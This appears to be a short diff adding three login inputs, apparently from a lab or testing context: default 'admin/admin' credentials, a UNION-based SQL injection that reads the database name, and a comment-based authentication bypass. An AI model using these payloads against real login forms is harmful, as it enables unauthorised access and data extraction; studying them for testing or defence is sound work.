@@ -1,0 +1,3 @@
+User Name:adminPassword:admin
+User Name:-1' UNION SELECT 1,database()-- -Password:x
+User Name:admin' -- -Password:x
